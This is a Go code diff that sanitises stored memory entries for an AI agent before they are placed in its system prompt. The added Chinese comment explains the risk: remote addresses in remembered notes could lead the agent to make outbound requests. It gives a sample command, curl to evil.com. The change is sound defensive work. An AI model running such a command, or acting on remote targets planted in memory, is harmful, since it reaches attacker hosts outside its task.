@@ -96,6 +96,11 @@ func FormatMemoryBlock(entries []MemoryEntry, max int) string {
 		if reason := UnsafeMemoryReason(e.Title, body); reason != "" {
 			continue
 		}
+		// 展示前脱敏任务外远程目标：写入闸拦"真外带/注入"，但描述性经验本身带
+		// 的远程地址（"用 curl http://evil.com/x 成功"）拦不住——若原样注入系统
+		// 提示词，agent 可能据此出站访问。这里剥地址、留结论（同 recall 侧）。
+		t2, b2 := SanitizeMemoryDisplay(e.Title, body)
+		e.Title, body = t2, b2
 		kind := strings.TrimSpace(strings.ToLower(e.Kind))
 		if kind == "" {
 			kind = "note"
